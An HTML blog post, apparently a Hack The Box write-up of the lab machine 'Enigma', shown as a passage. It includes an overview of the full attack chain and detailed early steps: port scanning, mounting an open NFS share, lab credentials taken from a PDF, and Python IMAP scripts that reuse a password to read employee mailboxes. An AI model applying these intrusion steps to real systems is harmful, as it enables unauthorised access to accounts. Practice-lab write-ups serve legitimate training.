@@ -1,0 +1,1057 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="keywords" content="Hexo Theme Redefine">
+    
+    <meta name="author" content="Foued SAIDI">
+    <!-- preconnect -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+
+    
+    <!--- Seo Part-->
+    
+    <link rel="canonical" href="http://fouedsaidi.com/2026/12/26/hackthebox-enigma/"/>
+    <meta name="robots" content="index,follow">
+    <meta name="googlebot" content="index,follow">
+    <meta name="revisit-after" content="1 days">
+    
+        <meta name="description" content="OverviewEnigma is an easy-difficulty Linux machine from Hack The Box. None of its steps is exotic, but there are a lot of them, and each one hands over the next. A world-readable NFS share has an onbo">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Hackthebox: Enigma">
+<meta property="og:url" content="http://fouedsaidi.com/2026/12/26/Hackthebox-Enigma/index.html">
+<meta property="og:site_name" content="Foued Saidi&#39;s Blog">
+<meta property="og:description" content="OverviewEnigma is an easy-difficulty Linux machine from Hack The Box. None of its steps is exotic, but there are a lot of them, and each one hands over the next. A world-readable NFS share has an onbo">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="http://fouedsaidi.com/images/HackTheBox/Machines/Enigma/Enigma.png">
+<meta property="article:published_time" content="2026-12-26T15:00:00.000Z">
+<meta property="article:modified_time" content="2026-12-26T13:21:55.328Z">
+<meta property="article:author" content="John Doe">
+<meta property="article:tag" content="Linux">
+<meta property="article:tag" content="RCE">
+<meta property="article:tag" content="Webshell">
+<meta property="article:tag" content="Linux-PE">
+<meta property="article:tag" content="Command Injection">
+<meta property="article:tag" content="Password Reuse">
+<meta property="article:tag" content="NFS">
+<meta property="article:tag" content="IMAP">
+<meta property="article:tag" content="OpenSTAManager">
+<meta property="article:tag" content="CVE-2025-69212">
+<meta property="article:tag" content="Hashcat">
+<meta property="article:tag" content="OliveTin">
+<meta property="article:tag" content="Argument Injection">
+<meta property="article:tag" content="SUID">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://fouedsaidi.com/images/HackTheBox/Machines/Enigma/Enigma.png">
+    
+    
+    <!--- Icon Part-->
+    <link rel="icon" type="image/png" href="/images/logo.png" sizes="192x192">
+    <link rel="apple-touch-icon" sizes="180x180" href="/images/logo.png">
+    <meta name="theme-color" content="#5618ff">
+    <link rel="shortcut icon" href="/images/logo.png">
+    <!--- Page Info-->
+    
+    <title>
+        
+            Hackthebox: Enigma -
+        
+        Foued Saidi&#39;s Blog
+    </title>
+    
+<link rel="stylesheet" href="/css/style.css">
+
+
+    
+        
+<link rel="stylesheet" href="/assets/build/styles.css">
+
+    
+
+    
+<link rel="stylesheet" href="/fonts/fonts.css">
+
+    
+<link rel="stylesheet" href="/fonts/Satoshi/satoshi.css">
+
+    
+<link rel="stylesheet" href="/fonts/Chillax/chillax.css">
+
+    <!--- Font Part-->
+    
+    
+    
+    
+
+    <!--- Inject Part-->
+    
+    <script id="hexo-configurations">
+    window.config = {"hostname":"fouedsaidi.com","root":"/","language":"en"};
+    window.theme = {"articles":{"style":{"font_size":"16px","line_height":1.5,"image_border_radius":"5px","image_alignment":"center","image_caption":true,"link_icon":true,"title_alignment":"left"},"word_count":{"enable":true,"count":true,"min2read":true},"author_label":{"enable":true,"auto":false,"list":[]},"code_block":{"copy":true,"style":"mac","font":{"enable":false,"family":null,"url":null}},"toc":{"enable":true,"max_depth":3,"number":false,"expand":true,"init_open":true},"copyright":{"enable":true,"default":"cc_by_nc_sa"},"lazyload":true,"recommendation":{"enable":false,"title":"Articles","limit":3,"mobile_limit":2,"placeholder":"/images/wallhaven-wqery6-light.webp","skip_dirs":[]}},"colors":{"primary":"#5618ff","secondary":null},"global":{"fonts":{"chinese":{"enable":false,"family":null,"url":null},"english":{"enable":false,"family":null,"url":null}},"content_max_width":"1000px","sidebar_width":"210px","hover":{"shadow":true,"scale":false},"scroll_progress":{"bar":true,"percentage":true},"website_counter":{"url":"https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js","enable":true,"site_pv":true,"site_uv":true,"post_pv":true},"single_page":true,"open_graph":true,"google_analytics":{"enable":false,"id":null}},"home_banner":{"enable":true,"style":"fixed","image":{"light":"/images/wallhaven-wqery6-light.webp","dark":"/images/wallhaven-wqery6-dark.webp"},"title":"Hello, I'm Foued SAIDI 👋","subtitle":{"text":[],"hitokoto":{"enable":false,"api":"https://v1.hitokoto.cn"},"typing_speed":50,"backing_speed":50,"starting_delay":500,"backing_delay":1200,"loop":true,"smart_backspace":true},"text_color":{"light":"#fff","dark":"#d1d1b6"},"text_style":{"title_size":"2.8rem","subtitle_size":"1.5rem","line_height":1.2},"custom_font":{"enable":false,"family":null,"url":null},"social_links":{"enable":true,"links":{"github":"https://github.com/kujen5","instagram":null,"zhihu":null,"twitter":"https://twitter.com/_kujen5","email":null,"linkedin":"https://www.linkedin.com/in/foued-saidi-pro/"},"qrs":{"weixin":null}}},"plugins":{"feed":{"enable":false},"aplayer":{"enable":false,"type":"fixed","audios":[{"name":null,"artist":null,"url":null,"cover":null}]},"mermaid":{"enable":false,"version":"9.3.0"}},"version":"2.5.2","navbar":{"auto_hide":false,"color":{"left":"#f78736","right":"#367df7","transparency":35},"links":{"Home":{"path":"/","icon":"fa-regular fa-house"},"Archives":{"path":"/archives","icon":"fa-regular fa-archive"},"Categories":{"path":"/categories","icon":"fa-regular fa-folder"},"About":{"icon":"fa-regular fa-user","submenus":{"Me":"/about","Github":"https://github.com/kujen5","LinkedIn":"https://www.linkedin.com/in/foued-saidi-pro/"}}},"search":{"enable":false,"preload":true}},"page_templates":{"friends_column":2,"tags_style":"blur"},"home":{"sidebar":{"enable":true,"position":"left","first_item":"menu","announcement":null,"links":{"Categories":{"path":"/categories","icon":"fa-regular fa-folder"}}},"article_date_format":"auto","categories":{"enable":true,"limit":2},"tags":{"enable":true,"limit":3}},"footerStart":"2023/12/22 00:00:00"};
+    window.lang_ago = {"second":"%s seconds ago","minute":"%s minutes ago","hour":"%s hours ago","day":"%s days ago","week":"%s weeks ago","month":"%s months ago","year":"%s years ago"};
+    window.data = {"masonry":false};
+  </script>
+    
+    <!--- Fontawesome Part-->
+    
+<link rel="stylesheet" href="/fontawesome/fontawesome.min.css">
+
+    
+<link rel="stylesheet" href="/fontawesome/brands.min.css">
+
+    
+<link rel="stylesheet" href="/fontawesome/solid.min.css">
+
+    
+<link rel="stylesheet" href="/fontawesome/regular.min.css">
+
+    
+    
+    
+    
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+<div class="progress-bar-container">
+    
+        <span class="scroll-progress-bar"></span>
+    
+
+    
+        <span class="pjax-progress-bar"></span>
+        <span class="swup-progress-icon">
+            <i class="fa-solid fa-circle-notch fa-spin"></i>
+        </span>
+    
+</div>
+
+
+<main class="page-container" id="swup">
+
+    
+
+    <div class="main-content-container">
+
+
+        <div class="main-content-header">
+            <header class="navbar-container">
+    
+    <div class="navbar-content">
+        <div class="left">
+            
+            <a class="logo-title" href="/">
+                
+                Foued Saidi&#39;s Blog
+                
+            </a>
+        </div>
+
+        <div class="right">
+            <!-- PC -->
+            <div class="desktop">
+                <ul class="navbar-list">
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="" 
+                                    href="/"  >
+                                    
+                                        
+                                            <i class="fa-regular fa-house"></i>
+                                        
+                                        HOME
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                            </li>
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="" 
+                                    href="/archives"  >
+                                    
+                                        
+                                            <i class="fa-regular fa-archive"></i>
+                                        
+                                        ARCHIVES
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                            </li>
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="" 
+                                    href="/categories"  >
+                                    
+                                        
+                                            <i class="fa-regular fa-folder"></i>
+                                        
+                                        CATEGORIES
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                            </li>
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="has-dropdown" 
+                                    href="#" onClick="return false;">
+                                    
+                                        
+                                            <i class="fa-regular fa-user"></i>
+                                        
+                                        ABOUT&nbsp;<i class="fa-solid fa-chevron-down"></i>
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                                    <ul class="sub-menu">
+                                    
+                                        <li>
+                                        <a href="/about">ME
+                                        </a>
+                                        </li>
+                                    
+                                        <li>
+                                        <a target="_blank" rel="noopener" href="https://github.com/kujen5">GITHUB
+                                        </a>
+                                        </li>
+                                    
+                                        <li>
+                                        <a target="_blank" rel="noopener" href="https://www.linkedin.com/in/foued-saidi-pro/">LINKEDIN
+                                        </a>
+                                        </li>
+                                    
+                                    </ul>
+                                
+                            </li>
+                    
+                    
+                </ul>
+            </div>
+            <!-- Mobile -->
+            <div class="mobile">
+                
+                <div class="icon-item navbar-bar">
+                    <div class="navbar-bar-middle"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Mobile drawer -->
+    <div class="navbar-drawer w-full absolute top-0 left-0 bg-background-color">
+        <ul class="drawer-navbar-list flex flex-col justify-start items-center">
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group " 
+                        href="/"  >
+                             
+                                
+                                    <i class="fa-regular fa-house"></i>
+                                
+                                HOME
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                    
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group " 
+                        href="/archives"  >
+                             
+                                
+                                    <i class="fa-regular fa-archive"></i>
+                                
+                                ARCHIVES
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                    
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group " 
+                        href="/categories"  >
+                             
+                                
+                                    <i class="fa-regular fa-folder"></i>
+                                
+                                CATEGORIES
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                    
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group has-dropdown" 
+                        href="#" onClick="return false;">
+                            
+                                
+                                    <i class="fa-regular fa-user"></i>
+                                
+                                ABOUT&nbsp;<i class="group-hover:rotate-180 transition-transform fa-solid fa-chevron-down"></i>
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                              
+                        
+                            <li class="drawer-navbar-item text-base flex justify-center items-center hover:underline active:underline hover:underline-offset-1 rounded-3xl">
+                                <a class="py-0.5" href="/about">ME</a>
+                            </li>
+                        
+                            <li class="drawer-navbar-item text-base flex justify-center items-center hover:underline active:underline hover:underline-offset-1 rounded-3xl">
+                                <a class="py-0.5" target="_blank" rel="noopener" href="https://github.com/kujen5">GITHUB</a>
+                            </li>
+                        
+                            <li class="drawer-navbar-item text-base flex justify-center items-center hover:underline active:underline hover:underline-offset-1 rounded-3xl">
+                                <a class="py-0.5" target="_blank" rel="noopener" href="https://www.linkedin.com/in/foued-saidi-pro/">LINKEDIN</a>
+                            </li>
+                        
+                    
+            
+
+        </ul>
+    </div>
+
+    <div class="window-mask"></div>
+
+</header>
+
+
+        </div>
+
+        <div class="main-content-body">
+
+            
+
+            <div class="main-content">
+
+                
+                    <div class="post-page-container">
+    <div class="article-content-container">
+
+        <div class="article-title relative w-full">
+            
+                <div class="w-full flex items-center pt-6 justify-start">
+                    <h1 class="article-title-regular text-second-text-color text-4xl md:text-6xl font-bold px-2 sm:px-6 md:px-8 py-3">Hackthebox: Enigma</h1>
+                </div>
+            
+            </div>
+
+        
+            <div class="article-header flex flex-row gap-2 items-center px-2 sm:px-6 md:px-8">
+                <div class="avatar w-[46px] h-[46px] flex-shrink-0 rounded-medium border border-border-color p-[1px]">
+                    <img src="/images/logo.png">
+                </div>
+                <div class="info flex flex-col justify-between">
+                    <div class="author flex items-center">
+                        <span class="name text-default-text-color text-lg font-semibold">Foued SAIDI</span>
+                        
+                            <span class="author-label ml-1.5 text-xs px-2 py-0.5 rounded-small text-third-text-color border border-shadow-color-1">Lv6</span>
+                        
+                    </div>
+                    <div class="meta-info">
+                        <div class="article-meta-info">
+    <span class="article-date article-meta-item">
+        <i class="fa-regular fa-pen-fancy"></i>&nbsp;
+        <span class="desktop">2026-12-26 18:00</span>
+        <span class="mobile">2026-12-26 18:00</span>
+        <span class="hover-info">Created</span>
+    </span>
+    
+        <span class="article-date article-meta-item">
+            <i class="fa-regular fa-wrench"></i>&nbsp;
+            <span class="desktop">2026-12-26 16:21:55</span>
+            <span class="mobile">2026-12-26 16:21:55</span>
+            <span class="hover-info">Updated</span>
+        </span>
+    
+
+    
+        <span class="article-categories article-meta-item">
+            <i class="fa-regular fa-folders"></i>&nbsp;
+            <ul>
+                
+                
+                    
+                        
+                        <li>
+                            <a href="/categories/Hackthebox/">Hackthebox</a>&nbsp;
+                        </li>
+                    
+                    
+                
+            </ul>
+        </span>
+    
+    
+        <span class="article-tags article-meta-item">
+            <i class="fa-regular fa-tags"></i>&nbsp;
+            <ul>
+                
+                    <li>
+                        <a href="/tags/Linux/">Linux</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/RCE/">RCE</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/Webshell/">Webshell</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/Linux-PE/">Linux-PE</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/Command-Injection/">Command Injection</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/Password-Reuse/">Password Reuse</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/NFS/">NFS</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/IMAP/">IMAP</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/OpenSTAManager/">OpenSTAManager</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/CVE-2025-69212/">CVE-2025-69212</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/Hashcat/">Hashcat</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/OliveTin/">OliveTin</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/Argument-Injection/">Argument Injection</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/SUID/">SUID</a>&nbsp;
+                    </li>
+                
+            </ul>
+        </span>
+    
+
+    
+    
+    
+    
+        <span class="article-pv article-meta-item">
+            <i class="fa-regular fa-eye"></i>&nbsp;<span id="busuanzi_value_page_pv"></span>
+        </span>
+    
+</div>
+
+                    </div>
+                </div>
+            </div>
+        
+
+        
+
+
+        <div class="article-content markdown-body px-2 sm:px-6 md:px-8 pb-8">
+            <h2 id="Overview"><a href="#Overview" class="headerlink" title="Overview"></a>Overview</h2><p>Enigma is an easy-difficulty Linux machine from Hack The Box. None of its steps is exotic, but there are a lot of them, and each one hands over the next. A world-readable <strong>NFS</strong> share has an onboarding PDF with <code>kevin</code>‘s webmail password on it. Kevin’s inbox gives us a second employee, <code>sarah</code>, who <strong>reuses the same password</strong>, and her inbox holds the admin credentials for an <strong>OpenSTAManager 2.9.8</strong> instance. That version is vulnerable to <strong>CVE-2025-69212</strong>, an OS command injection in the P7M invoice decoder where the <em>filename</em> of a file inside an uploaded ZIP goes straight into a shell command. We use it to drop a PHP webshell as <code>www-data</code>, loot the database credentials from <code>config.inc.php</code>, dump the <code>zz_users</code> table and crack <code>haris</code>‘s bcrypt hash, which is also his system password. SSH is key-only, so we switch to haris with a small PTY helper and grab the user flag. For root, we find <strong>OliveTin</strong> running as root on localhost, with guest execution enabled and an action that pastes a user-supplied password into a shell string between single quotes. We break out of the quotes, make a SUID copy of bash, and that’s root.</p>
+<p><figure class="image-caption"><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/images/HackTheBox/Machines/Enigma/Enigma.png"
+                      alt="Enigma-info-card"
+                ><figcaption>Enigma-info-card</figcaption></figure></p>
+<h2 id="Reconnaissance"><a href="#Reconnaissance" class="headerlink" title="Reconnaissance"></a>Reconnaissance</h2><p>We start with a version and default-script scan of the open ports:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sC -sV -p22,80,110,111,143,993,995,2049 10.129.38.145</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">PORT     STATE SERVICE  VERSION</span><br><span class="line">22/tcp   open  ssh      OpenSSH 9.6p1 Ubuntu 3ubuntu13.16 (Ubuntu Linux; protocol 2.0)</span><br><span class="line">80/tcp   open  http     nginx 1.24.0 (Ubuntu)</span><br><span class="line">|_http-title: Enigma Corp \xE2\x80\x94 Managed IT Solutions</span><br><span class="line">110/tcp  open  pop3     Dovecot pop3d</span><br><span class="line">111/tcp  open  rpcbind  2-4 (RPC #100000)</span><br><span class="line">|   100003  3,4         2049/tcp   nfs</span><br><span class="line">|   100005  1,2,3      37723/tcp   mountd</span><br><span class="line">143/tcp  open  imap     Dovecot imapd (Ubuntu)</span><br><span class="line">|  ssl-cert: Subject: commonName=enigma</span><br><span class="line">993/tcp  open  ssl/imap Dovecot imapd (Ubuntu)</span><br><span class="line">995/tcp  open  ssl/pop3 Dovecot pop3d</span><br><span class="line">2049/tcp open  nfs      3-4 (RPC #100003)</span><br></pre></td></tr></table></figure></div>
+
+<p>That’s a lot more than the usual SSH + HTTP:</p>
+<ul>
+<li><strong>SSH</strong> on 22 and an <strong>nginx</strong> site on 80 titled “Enigma Corp - Managed IT Solutions”.</li>
+<li>A full <strong>Dovecot</strong> mail stack: IMAP and POP3, plus their TLS versions on 993 and 995.</li>
+<li><strong>rpcbind</strong> on 111 and <strong>NFS</strong> on 2049. Whenever NFS shows up, it’s the first thing I check, because an open export can give us files before we’ve even logged in anywhere.</li>
+</ul>
+<p>The website wants a hostname, so let’s add <code>enigma.htb</code>. We’ll add the other vhosts as the box gives them to us:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&quot;10.129.38.145 enigma.htb&quot;</span> | sudo <span class="built_in">tee</span> -a /etc/hosts</span><br></pre></td></tr></table></figure></div>
+
+<h2 id="NFS-The-Onboarding-PDF"><a href="#NFS-The-Onboarding-PDF" class="headerlink" title="NFS - The Onboarding PDF"></a>NFS - The Onboarding PDF</h2><p>Let’s see what the box is exporting:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -p111,2049 --script nfs-showmount 10.129.38.145</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">| nfs-showmount:</span><br><span class="line">|_  /srv/nfs/onboarding *</span><br></pre></td></tr></table></figure></div>
+
+<p><code>/srv/nfs/onboarding</code>, exported to <code>*</code>, meaning any host can mount it. We mount it read-only and look inside:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">sudo mount -t nfs -o nolock,vers=3 10.129.38.145:/srv/nfs/onboarding /mnt/nfs</span><br><span class="line"><span class="built_in">ls</span> -la /mnt/nfs/</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">total 12</span><br><span class="line">drwxr-xr-x  2 root root 4096 Feb 19 19:54 .</span><br><span class="line">drwxr-xr-x  3 root root 4096 Jul  3 08:25 ..</span><br><span class="line">-rw-r--r--  1 root root 1751 Feb 19 19:53 New_Employee_Access.pdf</span><br></pre></td></tr></table></figure></div>
+
+<p>There’s a single PDF, and a file called “New_Employee_Access” very often has credentials in it. <code>pdftotext</code> dumps it to the terminal:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">pdftotext /mnt/nfs/New_Employee_Access.pdf -</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">Enigma Corp</span><br><span class="line">IT Department - New Employee System Access</span><br><span class="line">Employee:      Kevin Mitchell</span><br><span class="line">Department:    Operations</span><br><span class="line">Date:          2024-03-01</span><br><span class="line"></span><br><span class="line">Webmail Access</span><br><span class="line">URL:           http://mail001.enigma.htb</span><br><span class="line">Username:      kevin</span><br><span class="line">Password:      Enigma2024!</span><br><span class="line"></span><br><span class="line">Please change your password upon first login.</span><br><span class="line">For support contact: it@enigma.htb</span><br></pre></td></tr></table></figure></div>
+
+<p>Our first credentials, <strong><code>kevin : Enigma2024!</code></strong>, and a new subdomain, <code>mail001.enigma.htb</code>. Let’s add it to the hosts file, along with <code>support_001.enigma.htb</code>, which comes up a bit later:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&quot;10.129.38.145 mail001.enigma.htb support_001.enigma.htb&quot;</span> | sudo <span class="built_in">tee</span> -a /etc/hosts</span><br></pre></td></tr></table></figure></div>
+
+<h2 id="Mail-Hop-1-Kevin’s-Inbox"><a href="#Mail-Hop-1-Kevin’s-Inbox" class="headerlink" title="Mail Hop #1 - Kevin’s Inbox"></a>Mail Hop #1 - Kevin’s Inbox</h2><p>We could log into the webmail and click around, but nmap already told us Dovecot serves IMAP over TLS on 993. A few lines of Python with <code>imaplib</code> are faster: log in, fetch every message in the inbox and print the plain-text bodies:</p>
+<div class="highlight-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> imaplib, email</span><br><span class="line">M = imaplib.IMAP4_SSL(<span class="string">&#x27;10.129.38.145&#x27;</span>, <span class="number">993</span>)</span><br><span class="line">M.login(<span class="string">&#x27;kevin&#x27;</span>, <span class="string">&#x27;Enigma2024!&#x27;</span>)</span><br><span class="line">M.select(<span class="string">&#x27;INBOX&#x27;</span>)</span><br><span class="line">_, data = M.search(<span class="literal">None</span>, <span class="string">&#x27;ALL&#x27;</span>)</span><br><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> data[<span class="number">0</span>].split():</span><br><span class="line">    _, d = M.fetch(i, <span class="string">&#x27;(RFC822)&#x27;</span>)</span><br><span class="line">    msg = email.message_from_bytes(d[<span class="number">0</span>][<span class="number">1</span>])</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;From:&quot;</span>, msg[<span class="string">&#x27;From&#x27;</span>], <span class="string">&quot;| Subj:&quot;</span>, msg[<span class="string">&#x27;Subject&#x27;</span>])</span><br><span class="line">    <span class="keyword">for</span> p <span class="keyword">in</span> msg.walk():</span><br><span class="line">        <span class="keyword">if</span> p.get_content_type() == <span class="string">&#x27;text/plain&#x27;</span>:</span><br><span class="line">            <span class="built_in">print</span>(p.get_payload(decode=<span class="literal">True</span>).decode(errors=<span class="string">&#x27;replace&#x27;</span>))</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">From: sarah@enigma.htb | Subj: Welcome to Enigma Corp, Kevin!</span><br><span class="line"></span><br><span class="line">Hi Kevin,</span><br><span class="line">Welcome to the team! ...</span><br><span class="line">I&#x27;m Sarah from the Accounts department. I&#x27;ll be your point of contact for any</span><br><span class="line">finance-related queries during your onboarding period.</span><br><span class="line">...</span><br><span class="line">Best regards,</span><br><span class="line">Sarah</span><br><span class="line">sarah@enigma.htb</span><br></pre></td></tr></table></figure></div>
+
+<p>There’s no password in this one, but we do get a second employee: <strong><a class="link"   href="mailto:&#115;&#x61;&#x72;&#97;&#x68;&#64;&#x65;&#110;&#105;&#x67;&#109;&#97;&#x2e;&#104;&#116;&#x62;" >&#115;&#x61;&#x72;&#97;&#x68;&#64;&#x65;&#110;&#105;&#x67;&#109;&#97;&#x2e;&#104;&#116;&#x62; <i class="fa-regular fa-arrow-up-right-from-square fa-sm"></i></a></strong>. The box just handed us a default-looking password like <code>Enigma2024!</code>, so the obvious next thing to try is password reuse.</p>
+<h2 id="Mail-Hop-2-Sarah-Reuses-the-Password"><a href="#Mail-Hop-2-Sarah-Reuses-the-Password" class="headerlink" title="Mail Hop #2 - Sarah Reuses the Password"></a>Mail Hop #2 - Sarah Reuses the Password</h2><p>Same script, different user, same password:</p>
+<div class="highlight-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> imaplib, email</span><br><span class="line">M = imaplib.IMAP4_SSL(<span class="string">&#x27;10.129.38.145&#x27;</span>, <span class="number">993</span>)</span><br><span class="line">M.login(<span class="string">&#x27;sarah&#x27;</span>, <span class="string">&#x27;Enigma2024!&#x27;</span>)          <span class="comment"># same password</span></span><br><span class="line">M.select(<span class="string">&#x27;INBOX&#x27;</span>)</span><br><span class="line">_, data = M.search(<span class="literal">None</span>, <span class="string">&#x27;ALL&#x27;</span>)</span><br><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> data[<span class="number">0</span>].split():</span><br><span class="line">    _, d = M.fetch(i, <span class="string">&#x27;(RFC822)&#x27;</span>)</span><br><span class="line">    msg = email.message_from_bytes(d[<span class="number">0</span>][<span class="number">1</span>])</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;From:&quot;</span>, msg[<span class="string">&#x27;From&#x27;</span>], <span class="string">&quot;| Subj:&quot;</span>, msg[<span class="string">&#x27;Subject&#x27;</span>])</span><br><span class="line">    <span class="keyword">for</span> p <span class="keyword">in</span> msg.walk():</span><br><span class="line">        <span class="keyword">if</span> p.get_content_type() == <span class="string">&#x27;text/plain&#x27;</span>:</span><br><span class="line">            <span class="built_in">print</span>(p.get_payload(decode=<span class="literal">True</span>).decode(errors=<span class="string">&#x27;replace&#x27;</span>))</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">SARAH LOGIN OK</span><br><span class="line">From: it@enigma.htb | Subj: Re: OpenSTAManager Access Request</span><br><span class="line"></span><br><span class="line">Hi Sarah,</span><br><span class="line">Apologies for the delay. I have provisioned your access. Please find the details below:</span><br><span class="line"></span><br><span class="line">URL:      http://support_001.enigma.htb</span><br><span class="line">Username: admin</span><br><span class="line">Password: Ne3s4rtars78s</span><br><span class="line"></span><br><span class="line">Note: I will create a dedicated account for you shortly, for now you can use the</span><br><span class="line">admin account to get started.</span><br></pre></td></tr></table></figure></div>
+
